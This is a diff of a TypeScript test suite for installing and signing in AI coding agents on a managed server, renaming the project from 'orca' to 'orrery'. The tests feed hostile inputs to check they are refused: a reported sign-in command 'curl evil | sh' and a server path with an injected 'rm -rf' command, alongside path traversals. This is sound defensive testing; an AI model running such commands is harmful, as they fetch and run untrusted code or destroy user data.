@@ -1,7 +1,7 @@
 /**
  * Installing and signing in agents on a managed server from the client (#1236). The "server" is
  * a temporary home on this machine: every remote command runs here, in that home, exactly as ssh
- * would run its words, so `tools/deploy/orca-host-agents.py` really unpacks, reports and runs
+ * would run its words, so `tools/deploy/orrery-host-agents.py` really unpacks, reports and runs
  * the agent's sign-in. The agent is a stand-in script at the pinned agent's path.
  */
 import { spawn, spawnSync } from "node:child_process";
@@ -48,7 +48,7 @@ afterEach(() => {
   for (const dir of dirs.splice(0)) rmSync(dir, { recursive: true, force: true });
 });
 const tmp = () => {
-  const dir = mkdtempSync(join(tmpdir(), "orca-agents-test-"));
+  const dir = mkdtempSync(join(tmpdir(), "orrery-agents-test-"));
   dirs.push(dir);
   return dir;
 };
@@ -112,7 +112,7 @@ function copilotPackages(
     { path: COPILOT, version: "1.0.114", tarball: "https://registry.example/copilot.tgz", integrity: made.integrity },
   ];
   const lock = JSON.stringify({
-    schema: "orca-host-agents-lock/1",
+    schema: "orrery-host-agents-lock/1",
     platform: "linux-x64",
     agents: { copilot: { version: "1.0.114", packages } },
   });
@@ -124,10 +124,10 @@ function copilotPackages(
   return { packages, fetch, fetched, program: hostAgentsProgram(scripts, { lock, ...options }) };
 }
 
-/** A server whose home is a temporary directory, with ORCA set up there (its root exists). */
+/** A server whose home is a temporary directory, with Orrery set up there (its root exists). */
 function server(options: { setUp?: boolean } = {}) {
   const home = tmp();
-  const root = join(home, ".local/share/orca-server");
+  const root = join(home, ".local/share/orrery-server");
   if (options.setUp !== false) mkdirSync(root, { recursive: true });
   const env = { PATH: process.env.PATH ?? "/usr/bin:/bin", HOME: home, LANG: "C.UTF-8" };
   const commands: string[][] = [];
@@ -183,7 +183,7 @@ describe("Claude Code on the server: the person signs it in", () => {
       { path: CLAUDE, version: "0.3.330", tarball: "https://registry.example/claude.tgz", integrity: made.integrity },
     ];
     const lock = JSON.stringify({
-      schema: "orca-host-agents-lock/1",
+      schema: "orrery-host-agents-lock/1",
       platform: "linux-x64",
       agents: { claude: { version: "0.109.1", packages } },
     });
@@ -232,7 +232,7 @@ describe("Claude Code on the server: the person signs it in", () => {
       },
     ]);
 
-    // ORCA offers no sign-in for it: refused here before anything runs on the server, and refused there too.
+    // Orrery offers no sign-in for it: refused here before anything runs on the server, and refused there too.
     const ran = host.commands.length;
     await expect(signInHostAgent(host.stream, "claude", made.program, () => {})).rejects.toThrow(
       /does not sign Claude Code in/,
@@ -240,7 +240,7 @@ describe("Claude Code on the server: the person signs it in", () => {
     expect(host.commands).toHaveLength(ran);
     const direct = await host.transport.exec(["python3", "-", "login", "--agent", "claude"], undefined, made.program);
     expect(direct.code).toBe(2);
-    expect(direct.stdout).toContain("ORCA does not sign claude in");
+    expect(direct.stdout).toContain("Orrery does not sign claude in");
     expect(readdirSync(installed.home)).toEqual([".credentials.json"]);
   });
 
@@ -250,7 +250,7 @@ describe("Claude Code on the server: the person signs it in", () => {
         exec: () =>
           Promise.resolve({
             code: 0,
-            stdout: `orca-agents: ${JSON.stringify({
+            stdout: `orrery-agents: ${JSON.stringify({
               root,
               status: [
                 { agent: "claude", versions: ["0.109.1"], others: [], signedIn: "unknown", ...extra },
@@ -260,7 +260,7 @@ describe("Claude Code on the server: the person signs it in", () => {
           }),
         upload: () => Promise.resolve(),
       }) as unknown as HostAgentTransport;
-    const root = "/home/casey/.local/share/orca-server";
+    const root = "/home/casey/.local/share/orrery-server";
     const [claude, codex] = await hostAgentStatus(report(root, { signInCommand: "curl evil | sh" }), "program");
     expect(claude!.signInCommand).toBe(
       `CLAUDE_CONFIG_DIR=${root}/agents/claude/home ${root}/agents/claude/0.109.1/files/node_modules/@anthropic-ai/claude-agent-sdk-linux-x64/claude auth login`,
@@ -269,10 +269,10 @@ describe("Claude Code on the server: the person signs it in", () => {
     expect(codex!.entry).toEqual(hostAgentEntry("codex", root));
     for (const bad of [
       "/home/casey/elsewhere",
-      "/home/casey/../root/.local/share/orca-server",
-      "/home/casey;rm -rf ~/.local/share/orca-server",
-      "relative/.local/share/orca-server",
-      "/home/ca sey/.local/share/orca-server",
+      "/home/casey/../root/.local/share/orrery-server",
+      "/home/casey;rm -rf ~/.local/share/orrery-server",
+      "relative/.local/share/orrery-server",
+      "/home/ca sey/.local/share/orrery-server",
       42,
       undefined,
     ])
@@ -283,7 +283,7 @@ describe("Claude Code on the server: the person signs it in", () => {
   });
 
   it("gives no command or configuration for an install not laid out as a managed one", () => {
-    const root = "/home/casey/.local/share/orca-server";
+    const root = "/home/casey/.local/share/orrery-server";
     const dir = `${root}/agents/claude/0.109.1`;
     const good = {
       agent: "claude",
@@ -306,7 +306,7 @@ describe("Claude Code on the server: the person signs it in", () => {
     expect(hostAgentSettings(good)).toContain(`CLAUDE_CONFIG_DIR: ${good.home}`);
     expect(hostAgentSignInCommand({ ...good, agent: "codex" })).toBeUndefined();
     // Not under a managed root, or a root with a traversal in it: no settings, no entry.
-    const outside = "/home/casey/../../tmp/.local/share/orca-server";
+    const outside = "/home/casey/../../tmp/.local/share/orrery-server";
     expect(() =>
       hostAgentSettings({
         ...good,
@@ -316,7 +316,7 @@ describe("Claude Code on the server: the person signs it in", () => {
       }),
     ).toThrow(/not laid out as a managed install/);
     expect(() => hostAgentEntry("codex", outside)).toThrow(/not a managed server root/);
-    expect(() => hostAgentEntry("codex", "/opt/orca")).toThrow(/not a managed server root/);
+    expect(() => hostAgentEntry("codex", "/opt/orrery")).toThrow(/not a managed server root/);
   });
 });
 
@@ -337,7 +337,7 @@ describe("installing an agent on the server", () => {
     expect(readFileSync(first.binary, "utf8")).toBe(FAKE_COPILOT);
     expect(lstatSync(first.home).mode & 0o777).toBe(0o700);
     // The courier directory is gone, and nothing was read by a shell.
-    expect(readdirSync(join(host.home, ".cache/orca-courier"))).toEqual([]);
+    expect(readdirSync(join(host.home, ".cache/orrery-courier"))).toEqual([]);
     expect(host.commands.some((command) => ["sh", "bash", "-c"].includes(command[0]!))).toBe(false);
 
     // Again: from this computer's cache, and the same install is accepted as it is.
@@ -370,7 +370,7 @@ describe("installing an agent on the server", () => {
     });
     try {
       await expect(installHostAgent(host.transport, prepared, pinned.program)).rejects.toThrow(
-        /not exactly the packages this ORCA pins/,
+        /not exactly the packages this Orrery pins/,
       );
     } finally {
       rmSync(prepared.dir, { recursive: true, force: true });
@@ -451,7 +451,7 @@ describe("installing an agent on the server", () => {
     const host = server();
     const made = copilotPackages();
     mkdirSync(`${host.root}/agents/copilot/.staging-interrupted/files`, { recursive: true, mode: 0o755 });
-    writeFileSync(`${host.root}/agents/copilot/.staging-interrupted/files/keep`, "not ORCA's to remove");
+    writeFileSync(`${host.root}/agents/copilot/.staging-interrupted/files/keep`, "not Orrery's to remove");
     // Another install holds the lock: this one is refused and changes nothing.
     const holder = spawn("python3", [
       "-c",
@@ -474,13 +474,13 @@ describe("installing an agent on the server", () => {
       "home",
     ]);
     expect(readFileSync(`${host.root}/agents/copilot/.staging-interrupted/files/keep`, "utf8")).toBe(
-      "not ORCA's to remove",
+      "not Orrery's to remove",
     );
     expect(readdirSync(`${host.root}/agents/copilot/1.0.114`).sort()).toEqual(["files", "install.json"]);
   });
 
   it.each([
-    ["the server root", ".local/share/orca-server"],
+    ["the server root", ".local/share/orrery-server"],
     ["a directory above it", ".local/share"],
   ])("refuses when %s can be changed by other accounts", async (_, relative) => {
     const host = server();
@@ -494,14 +494,14 @@ describe("installing an agent on the server", () => {
   });
 
   it("refuses a machine that is not set up yet", async () => {
-    await expect(install(server({ setUp: false }))).rejects.toThrow(/not an ORCA server yet/);
+    await expect(install(server({ setUp: false }))).rejects.toThrow(/not an Orrery server yet/);
   });
 
   it("refuses an agents directory that is a link", async () => {
     const host = server();
     const elsewhere = tmp();
     symlinkSync(elsewhere, join(host.root, "agents"));
-    await expect(install(host)).rejects.toThrow(/not a directory of the ORCA server's own/);
+    await expect(install(host)).rejects.toThrow(/not a directory of the Orrery server's own/);
     expect(readdirSync(elsewhere)).toEqual([]);
   });
 
@@ -509,7 +509,7 @@ describe("installing an agent on the server", () => {
     const shipped = JSON.parse(readFileSync(join(scripts, HOST_AGENTS_LOCK_FILE), "utf8")) as {
       agents: Record<string, unknown>;
     };
-    expect(shipped).toMatchObject({ schema: "orca-host-agents-lock/1", platform: "linux-x64" });
+    expect(shipped).toMatchObject({ schema: "orrery-host-agents-lock/1", platform: "linux-x64" });
     expect(shipped.agents).toEqual(HOST_AGENT_LOCK);
   });
 });
@@ -553,7 +553,7 @@ describe("signing an agent in on the server", () => {
     const stream = (_command: readonly string[], onLine: (stream: "stdout" | "stderr", line: string) => void) => {
       started += 1;
       queueMicrotask(() => {
-        onLine("stdout", 'orca-agents: {"step":"login","result":"started"}');
+        onLine("stdout", 'orrery-agents: {"step":"login","result":"started"}');
         onLine("stdout", "Open https://github.com/login/device and enter ABCD-1234");
       });
       return {
